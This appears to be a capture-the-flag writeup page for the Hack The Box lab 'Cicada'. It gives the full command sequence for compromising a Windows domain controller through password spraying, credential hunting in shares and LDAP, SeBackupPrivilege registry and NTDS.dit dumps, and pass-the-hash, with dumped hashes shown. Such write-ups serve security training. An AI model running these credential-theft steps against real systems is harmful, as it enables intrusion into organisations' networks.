@@ -1,0 +1,422 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>HTB Cicada - Hack The Box Writeup · Akshit</title>
+<meta name="description" content="HTB Cicada (Hack The Box) - full walkthrough by Akshit: enumeration, initial access and privilege escalation.">
+<meta name="theme-color" content="#030508">
+<meta name="color-scheme" content="dark">
+<link rel="canonical" href="https://akshitsec.com/writeups/htb-cicada.html">
+<meta property="og:type" content="article">
+<meta property="og:url" content="https://akshitsec.com/writeups/htb-cicada.html">
+<meta property="og:title" content="HTB Cicada - Hack The Box Writeup · Akshit">
+<meta property="og:description" content="HTB Cicada (Hack The Box) - full walkthrough by Akshit: enumeration, initial access and privilege escalation.">
+<meta property="og:image" content="https://akshitsec.com/assets/img/link-preview.jpg">
+<meta name="twitter:card" content="summary_large_image">
+<meta name="twitter:title" content="HTB Cicada - Hack The Box Writeup · Akshit">
+<meta name="twitter:description" content="HTB Cicada (Hack The Box) - full walkthrough by Akshit: enumeration, initial access and privilege escalation.">
+<meta name="twitter:image" content="https://akshitsec.com/assets/img/link-preview.jpg">
+<link rel="icon" href="data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 32 32'%3E%3Crect width='32' height='32' rx='7' fill='%236ba3ff'/%3E%3Cpath d='M9 24 16 8l7 16M12 18h8' fill='none' stroke='%23fff' stroke-width='3' stroke-linecap='round' stroke-linejoin='round'/%3E%3C/svg%3E">
+<link rel="apple-touch-icon" href="/assets/img/apple-touch-icon.png">
+<link rel="manifest" href="/site.webmanifest">
+<link rel="preload" href="../assets/fonts/grotesk.woff2" as="font" type="font/woff2" crossorigin>
+<link rel="stylesheet" href="../assets/css/style.css">
+<link rel="stylesheet" href="../assets/css/writeup.css">
+</head>
+<body class="wu-page">
+<a class="skip-link" href="#main-content">Skip to content</a>
+<div class="bg-orbs" aria-hidden="true"><i></i><i></i><i></i><i></i></div>
+<div class="bg-glow" aria-hidden="true"></div>
+<div class="noise" aria-hidden="true"></div>
+
+<header class="topbar scrolled">
+  <div class="wrap">
+    <a class="brand" href="../" aria-label="Akshit - home"><span class="logo">A</span>Akshit</a>
+    <a class="btn-sm wu-back" href="./">← all writeups</a>
+  </div>
+</header>
+
+<main class="wu-wrap" id="main-content">
+  <header class="wu-head">
+    <p class="eyebrow">Hack The Box · Windows · ~6 min read</p>
+    <h1>HTB Cicada</h1>
+    <div class="wu-meta"><span class="wu-pill">Windows</span><span class="wu-pill cat">Active Directory</span><span class="wu-pill diff">Easy</span></div>
+    <p class="wu-path">Guest SMB <span class="arr">→</span> RID brute + spray <span class="arr">→</span> creds in LDAP &amp; shares <span class="arr">→</span> SeBackupPrivilege <span class="arr">→</span> NTDS dump</p>
+    <div class="tags"><span class="tag">Active Directory</span><span class="tag">Password Spray</span><span class="tag">Credential Hunting</span><span class="tag">SeBackupPrivilege</span><span class="tag">NTDS</span></div>
+    <p class="wu-note">Capture flags are redacted. Lab IPs are on private training VPN ranges.</p>
+  </header>
+
+  <div class="wu-grid">
+    <aside class="wu-toc" aria-label="Contents"><p>contents</p><div class="toc">
+<ul>
+<li><a href="#attack-path-overview">Attack Path Overview</a></li>
+<li><a href="#1-enumeration-nmap">1. Enumeration - Nmap</a></li>
+<li><a href="#2-guest-smb-hr-notice">2. Guest SMB → HR Notice</a></li>
+<li><a href="#3-rid-brute-forcing">3. RID Brute Forcing</a></li>
+<li><a href="#4-password-spray-michaelwrightson">4. Password Spray → michael.wrightson</a></li>
+<li><a href="#5-ldap-description-davidorelious">5. LDAP Description → david.orelious</a></li>
+<li><a href="#6-dev-share-emilyoscars">6. DEV Share → emily.oscars</a></li>
+<li><a href="#7-foothold-winrm-as-emilyoscars">7. Foothold - WinRM as emily.oscars</a></li>
+<li><a href="#8-sebackupprivilege-local-administrator-hash-sam-dump">8. SeBackupPrivilege → Local Administrator Hash (SAM Dump)</a></li>
+<li><a href="#9-pass-the-hash-administrator">9. Pass-the-Hash → Administrator</a></li>
+<li><a href="#10-optional-full-domain-dump-ntdsdit-via-diskshadow">10. (Optional) Full Domain Dump - NTDS.dit via Diskshadow</a></li>
+<li><a href="#credential-summary">Credential Summary</a></li>
+<li><a href="#sebackupprivilege-reference">SeBackupPrivilege Reference</a></li>
+<li><a href="#lessons-learned">Lessons Learned</a></li>
+</ul>
+</div>
+</aside>
+    <article class="wu-body">
+<blockquote>
+<p><strong>Platform:</strong> Hack The Box
+<strong>OS:</strong> Windows Server 2022 (Active Directory)
+<strong>Domain:</strong> <code>cicada.htb</code> - DC <code>CICADA-DC</code> (<code>CICADA-DC.cicada.htb</code>)
+<strong>Difficulty:</strong> Easy</p>
+</blockquote>
+<h2 id="attack-path-overview">Attack Path Overview</h2>
+<ol>
+<li><strong>Recon</strong> – DC; no WinRM (HTTP) but WinRM over HTTPS available? Actually port 5985 open.</li>
+<li><strong>Guest SMB</strong> – the <code>HR</code> share contains <code>Notice from HR.txt</code> with a default new-hire password <code>Cicada$M6Corpb*@Lp#nZp!8</code>.</li>
+<li><strong>RID brute (guest)</strong> – enumerate all domain users.</li>
+<li><strong>Password spray</strong> – the default password is still valid for <strong><code>michael.wrightson</code></strong>.</li>
+<li><strong>LDAP description</strong> – as <code>michael.wrightson</code>, LDAP reveals <code>david.orelious</code>'s password <code>aRt$Lp#7t*VQ!3</code> in his description field.</li>
+<li><strong>DEV share</strong> – as <code>david.orelious</code>, the <code>DEV</code> share contains <code>Backup_script.ps1</code> with <code>emily.oscars</code>'s cleartext password <code>Q!3@Lp#M6b*7t*Vt</code>.</li>
+<li><strong>SeBackupPrivilege</strong> – <code>emily.oscars</code> is in <strong>Backup Operators</strong>; dump SAM/SYSTEM → local Administrator hash → Pass-the-Hash. Optionally dump NTDS.dit via diskshadow for all domain hashes.</li>
+</ol>
+<hr />
+<h2 id="1-enumeration-nmap">1. Enumeration - Nmap</h2>
+<pre><code class="language-bash">sudo nmap --min-rate 10000 -sCV -p- -Pn 10.129.76.26
+
+</code></pre>
+<pre><code>PORT     STATE SERVICE           VERSION
+53/tcp   open  domain            Simple DNS Plus
+88/tcp   open  kerberos-sec      Microsoft Windows Kerberos
+135/tcp  open  msrpc             Microsoft Windows RPC
+139/tcp  open  netbios-ssn       Microsoft Windows netbios-ssn
+389/tcp  open  ldap
+| ssl-cert: Subject: commonName=CICADA-DC.cicada.htb
+445/tcp  open  microsoft-ds?
+464/tcp  open  kpasswd5?
+636/tcp  open  ldapssl?
+3268/tcp open  ldap
+3269/tcp open  globalcatLDAPssl?
+5985/tcp open  http              Microsoft HTTPAPI httpd 2.0 (SSDP/UPnP)
+Service Info: OS: Windows
+|_clock-skew: mean: 6h59m56s
+
+</code></pre>
+<p>Domain <code>cicada.htb</code>, DC <code>CICADA-DC</code>, WinRM on 5985. Large clock skew (~7h) noted.</p>
+<hr />
+<h2 id="2-guest-smb-hr-notice">2. Guest SMB → HR Notice</h2>
+<pre><code class="language-bash">smbclient -L //10.129.76.26 -U 'guest'
+
+</code></pre>
+<pre><code>Sharename       Type      Comment
+ADMIN$          Disk      Remote Admin
+C$              Disk      Default share
+DEV             Disk
+HR              Disk
+IPC$            IPC       Remote IPC
+NETLOGON        Disk      Logon server share
+SYSVOL          Disk      Logon server share
+
+</code></pre>
+<p>Connect to the <code>HR</code> share and grab the notice:</p>
+<pre><code class="language-bash">smbclient //10.129.76.26/HR -U 'guest'
+# smb: \&gt; mget *
+
+</code></pre>
+<pre><code>cat Notice\ from\ HR.txt
+
+</code></pre>
+<pre><code>Dear new hire!
+
+Welcome to Cicada Corp! We're thrilled to have you join our team. As part of our
+security protocols, it's essential that you change your default password to something
+unique and secure.
+
+Your default password is: Cicada$M6Corpb*@Lp#nZp!8
+
+</code></pre>
+<pre><code>Default password: Cicada$M6Corpb*@Lp#nZp!8
+
+</code></pre>
+<hr />
+<h2 id="3-rid-brute-forcing">3. RID Brute Forcing</h2>
+<pre><code class="language-bash">netexec smb 10.129.76.26 -u 'guest' -p '' --rid-brute | grep -i 'sidtypeuser' | awk '{print $6}' | cut -d '\' -f2 | tee userlist2.txt
+
+</code></pre>
+<pre><code>Administrator
+Guest
+krbtgt
+CICADA-DC$
+john.smoulder
+sarah.dantelia
+michael.wrightson
+david.orelious
+emily.oscars
+
+</code></pre>
+<hr />
+<h2 id="4-password-spray-michaelwrightson">4. Password Spray → <code>michael.wrightson</code></h2>
+<p>Spray the default password across all users:</p>
+<pre><code class="language-bash">nxc smb 10.129.76.26 -d cicada.htb -u userlist2.txt -p 'Cicada$M6Corpb*@Lp#nZp!8' --continue-on-success
+
+</code></pre>
+<pre><code>SMB  10.129.76.26  445  CICADA-DC  [-] cicada.htb\Administrator:Cicada$M6Corpb*@Lp#nZp!8 STATUS_LOGON_FAILURE
+SMB  10.129.76.26  445  CICADA-DC  [-] cicada.htb\Guest:Cicada$M6Corpb*@Lp#nZp!8 STATUS_LOGON_FAILURE
+...
+SMB  10.129.76.26  445  CICADA-DC  [+] cicada.htb\michael.wrightson:Cicada$M6Corpb*@Lp#nZp!8
+SMB  10.129.76.26  445  CICADA-DC  [-] cicada.htb\david.orelious:Cicada$M6Corpb*@Lp#nZp!8 STATUS_LOGON_FAILURE
+SMB  10.129.76.26  445  CICADA-DC  [-] cicada.htb\emily.oscars:Cicada$M6Corpb*@Lp#nZp!8 STATUS_LOGON_FAILURE
+
+</code></pre>
+<p>Only <code>michael.wrightson</code> still uses the default password - everyone else has changed theirs.</p>
+<pre><code>michael.wrightson : Cicada$M6Corpb*@Lp#nZp!8
+
+</code></pre>
+<hr />
+<h2 id="5-ldap-description-davidorelious">5. LDAP Description → <code>david.orelious</code></h2>
+<pre><code class="language-bash">netexec ldap 10.129.76.26 -u 'michael.wrightson' -p 'Cicada$M6Corpb*@Lp#nZp!8' --users
+
+</code></pre>
+<pre><code>LDAP  10.129.76.26  389  CICADA-DC  -Username-             -Last PW Set-       -BadPW-  -Description-
+LDAP  10.129.76.26  389  CICADA-DC  Administrator          2024-08-26 16:08:03 1        Built-in account ...
+LDAP  10.129.76.26  389  CICADA-DC  ...
+LDAP  10.129.76.26  389  CICADA-DC  david.orelious         2024-03-14 08:17:29 1        Just in case I forget my password is aRt$Lp#7t*VQ!3
+LDAP  10.129.76.26  389  CICADA-DC  emily.oscars           2024-08-22 17:20:17 1
+
+</code></pre>
+<p><code>david.orelious</code> left his password in his LDAP description field.</p>
+<pre><code>david.orelious : aRt$Lp#7t*VQ!3
+
+</code></pre>
+<hr />
+<h2 id="6-dev-share-emilyoscars">6. DEV Share → <code>emily.oscars</code></h2>
+<p>With <code>david.orelious</code>'s creds, access the <code>DEV</code> share:</p>
+<pre><code class="language-bash">smbclient //10.129.76.26/DEV -U 'david.orelious' --password 'aRt$Lp#7t*VQ!3'
+# smb: \&gt; mget *
+
+</code></pre>
+<pre><code class="language-bash">cat Backup_script.ps1
+
+</code></pre>
+<pre><code class="language-powershell">$sourceDirectory = &quot;C:\smb&quot;
+$destinationDirectory = &quot;D:\Backup&quot;
+
+$username = &quot;emily.oscars&quot;
+$password = ConvertTo-SecureString &quot;Q!3@Lp#M6b*7t*Vt&quot; -AsPlainText -Force
+$credentials = New-Object System.Management.Automation.PSCredential($username, $password)
+$dateStamp = Get-Date -Format &quot;yyyyMMdd_HHmmss&quot;
+$backupFileName = &quot;smb_backup_$dateStamp.zip&quot;
+$backupFilePath = Join-Path -Path $destinationDirectory -ChildPath $backupFileName
+Compress-Archive -Path $sourceDirectory -DestinationPath $backupFilePath
+Write-Host &quot;Backup completed successfully. Backup file saved to: $backupFilePath&quot;
+
+</code></pre>
+<p>The backup script has <code>emily.oscars</code>'s password in cleartext.</p>
+<pre><code>emily.oscars : Q!3@Lp#M6b*7t*Vt
+
+</code></pre>
+<hr />
+<h2 id="7-foothold-winrm-as-emilyoscars">7. Foothold - WinRM as <code>emily.oscars</code></h2>
+<pre><code class="language-bash">evil-winrm -i 10.129.76.26 -u 'emily.oscars' -p 'Q!3@Lp#M6b*7t*Vt'
+
+</code></pre>
+<pre><code>*Evil-WinRM* PS C:\Users\emily.oscars.CICADA\Desktop&gt; cat user.txt
+[flag redacted]
+
+</code></pre>
+<p>Check privileges:</p>
+<pre><code class="language-powershell">whoami /all
+
+</code></pre>
+<pre><code>GROUP INFORMATION
+BUILTIN\Backup Operators     Alias  S-1-5-32-551  Mandatory group, Enabled by default, Enabled group
+BUILTIN\Remote Management Users
+
+PRIVILEGES INFORMATION
+Privilege Name                Description                    State
+============================= ============================== =======
+SeBackupPrivilege             Back up files and directories  Enabled
+SeRestorePrivilege            Restore files and directories  Enabled
+
+</code></pre>
+<p><code>emily.oscars</code> is in <strong>Backup Operators</strong> with <strong>SeBackupPrivilege</strong> enabled - she can read any file on the system regardless of ACLs.</p>
+<hr />
+<h2 id="8-sebackupprivilege-local-administrator-hash-sam-dump">8. SeBackupPrivilege → Local Administrator Hash (SAM Dump)</h2>
+<p>Extract the SAM and SYSTEM hives from the registry:</p>
+<pre><code class="language-powershell">reg save hklm\sam sam
+reg save hklm\system system
+
+</code></pre>
+<p>Transfer to Kali via SMB:</p>
+<pre><code class="language-bash"># On Kali:
+impacket-smbserver share . -smb2support
+
+</code></pre>
+<pre><code class="language-powershell"># On Windows:
+copy sam \\10.10.14.63\share\sam
+copy system \\10.10.14.63\share\system
+
+</code></pre>
+<p>Dump the local SAM hashes:</p>
+<pre><code class="language-bash">impacket-secretsdump -sam sam -system system LOCAL
+
+</code></pre>
+<pre><code>[*] Target system bootKey: 0x3c2b033757a49110a9ee680b46e8d620
+[*] Dumping local SAM hashes (uid:rid:lmhash:nthash)
+Administrator:500:aad3b435b51404eeaad3b435b51404ee:2b87e7c93a3e8a0ea4a581937016f341:::
+Guest:501:aad3b435b51404eeaad3b435b51404ee:31d6cfe0d16ae931b73c59d7e0c089c0:::
+DefaultAccount:503:aad3b435b51404eeaad3b435b51404ee:31d6cfe0d16ae931b73c59d7e0c089c0:::
+
+</code></pre>
+<pre><code>Administrator (local) : 2b87e7c93a3e8a0ea4a581937016f341   (NT hash)
+
+</code></pre>
+<hr />
+<h2 id="9-pass-the-hash-administrator">9. Pass-the-Hash → Administrator</h2>
+<blockquote>
+<p><strong>Note:</strong> the box IP changed mid-session (<code>10.129.76.26</code> → <code>10.129.76.33</code>).</p>
+</blockquote>
+<pre><code class="language-bash">evil-winrm -i 10.129.76.33 -u 'Administrator' -H '2b87e7c93a3e8a0ea4a581937016f341'
+
+</code></pre>
+<pre><code>*Evil-WinRM* PS C:\Users\Administrator\Desktop&gt; cat root.txt
+[flag redacted]
+
+</code></pre>
+<pre><code>root.txt : [flag redacted]
+
+</code></pre>
+<hr />
+<h2 id="10-optional-full-domain-dump-ntdsdit-via-diskshadow">10. (Optional) Full Domain Dump - NTDS.dit via Diskshadow</h2>
+<p>Since this is a DC, you can also dump all domain credentials using diskshadow to create a volume shadow copy of the <code>C:</code> drive:</p>
+<p>On Kali, create <code>viper.dsh</code>:</p>
+<pre><code class="language-bash">gedit viper.dsh
+
+</code></pre>
+<pre><code>set context persistent nowriters
+add volume c: alias viper
+create
+expose %viper% x:
+
+</code></pre>
+<pre><code class="language-bash">unix2dos viper.dsh
+
+</code></pre>
+<p>On the target (as emily.oscars with SeBackupPrivilege):</p>
+<pre><code class="language-powershell">cd c:\windows\tasks
+upload viper.dsh
+diskshadow /s viper.dsh
+robocopy /b x:\windows\ntds . ntds.dit
+reg save hklm\system c:\windows\tasks\system
+reg save hklm\sam c:\windows\tasks\sam
+
+</code></pre>
+<p>Transfer back to Kali:</p>
+<pre><code class="language-powershell">download ntds.dit
+download system
+download sam
+
+</code></pre>
+<p>Dump everything:</p>
+<pre><code class="language-bash">impacket-secretsdump -ntds ntds.dit -system system -sam sam LOCAL
+
+</code></pre>
+<pre><code>[*] Dumping local SAM hashes (uid:rid:lmhash:nthash)
+Administrator:500:aad3b435b51404eeaad3b435b51404ee:2b87e7c93a3e8a0ea4a581937016f341:::
+
+[*] Dumping Domain Credentials (domain\uid:rid:lmhash:nthash)
+Administrator:500:aad3b435b51404eeaad3b435b51404ee:2b87e7c93a3e8a0ea4a581937016f341:::
+CICADA-DC$:1000:aad3b435b51404eeaad3b435b51404ee:188c2f3cb7592e18d1eae37991dee696:::
+krbtgt:502:aad3b435b51404eeaad3b435b51404ee:3779000802a4bb402736bee52963f8ef:::
+cicada.htb\john.smoulder:1104:aad3b435b51404eeaad3b435b51404ee:0d33a055d07e231ce088a91975f28dc4:::
+cicada.htb\sarah.dantelia:1105:aad3b435b51404eeaad3b435b51404ee:d1c88b5c2ecc0e2679000c5c73baea20:::
+cicada.htb\michael.wrightson:1106:aad3b435b51404eeaad3b435b51404ee:b222964c9f247e6b225ce9e7c4276776:::
+cicada.htb\david.orelious:1108:aad3b435b51404eeaad3b435b51404ee:ef0bcbf3577b729dcfa6fbe1731d5a43:::
+cicada.htb\emily.oscars:1601:aad3b435b51404eeaad3b435b51404ee:559048ab2d168a4edf8e033d43165ee5:::
+
+</code></pre>
+<blockquote>
+<p>The output has two parts: <strong>local SAM hashes</strong> (the machine's own local accounts) and <strong>domain credentials</strong> from NTDS.dit (all domain users). On a DC, the local Administrator and domain Administrator are the same account.</p>
+</blockquote>
+<hr />
+<h2 id="credential-summary">Credential Summary</h2>
+<table>
+<thead>
+<tr>
+<th>Account</th>
+<th>Secret</th>
+<th>How obtained</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><code>michael.wrightson</code></td>
+<td><code>Cicada$M6Corpb*@Lp#nZp!8</code></td>
+<td>HR notice (default password) + spray</td>
+</tr>
+<tr>
+<td><code>david.orelious</code></td>
+<td><code>aRt$Lp#7t*VQ!3</code></td>
+<td>LDAP description field</td>
+</tr>
+<tr>
+<td><code>emily.oscars</code></td>
+<td><code>Q!3@Lp#M6b*7t*Vt</code></td>
+<td><code>Backup_script.ps1</code> on DEV share</td>
+</tr>
+<tr>
+<td><code>Administrator</code></td>
+<td><code>2b87e7c93a3e8a0ea4a581937016f341</code> (NT)</td>
+<td>SeBackupPrivilege → SAM dump → PtH</td>
+</tr>
+</tbody>
+</table>
+<h2 id="sebackupprivilege-reference">SeBackupPrivilege Reference</h2>
+<table>
+<thead>
+<tr>
+<th>Check</th>
+<th>Local SAM (reg dump)</th>
+<th>Domain NTDS (diskshadow)</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><code>BUILTIN\Backup Operators</code></td>
+<td>Required</td>
+<td>Required</td>
+</tr>
+<tr>
+<td><code>SeBackupPrivilege</code> Enabled</td>
+<td>Required</td>
+<td>Required</td>
+</tr>
+<tr>
+<td>Machine is a Domain Controller</td>
+<td>Not required</td>
+<td>Required</td>
+</tr>
+</tbody>
+</table>
+<h2 id="lessons-learned">Lessons Learned</h2>
+<ul>
+<li><strong>HR notices and default passwords</strong> are a real initial vector - always search SMB shares for readable documents before trying advanced attacks.</li>
+<li><strong>Credential chains</strong>: each user unlocks the next. <code>guest</code> → HR notice → spray → <code>michael.wrightson</code> → LDAP description → <code>david.orelious</code> → DEV share script → <code>emily.oscars</code>.</li>
+<li><strong>Never put passwords in LDAP description fields</strong> or backup scripts - both are easily enumerable.</li>
+<li><strong>Backup Operators / SeBackupPrivilege</strong> = read any file. On a non-DC, dump SAM+SYSTEM for local admin. On a DC, also dump NTDS.dit via diskshadow for every domain account.</li>
+<li><strong>SAM dump vs NTDS dump</strong>: SAM gives local accounts only; NTDS.dit (requires diskshadow on a DC) gives all domain credentials.</li>
+</ul>
+    </article>
+  </div>
+
+  <footer class="wu-foot"><a class="wu-nav prev" href="htb-certified.html"><span>&larr; Previous</span><b>HTB Certified</b></a><a class="wu-nav all" href="./">All writeups</a><a class="wu-nav next" href="ad-chain-crosslink.html"><span>Next &rarr;</span><b>Hacker Blueprint AD Chain: Crosslink</b></a></footer>
+</main>
+<script src="../assets/js/reading.js" defer></script>
+<script src="../assets/js/sky.js" defer></script>
+<script defer src="https://cloud.umami.is/script.js" data-website-id="92a94c29-3f45-4039-b0b6-ba77ecda8b3b" data-domains="akshitsec.com" data-exclude-hash="true" data-performance="true" data-errors="true"></script>
+</body>
+</html>
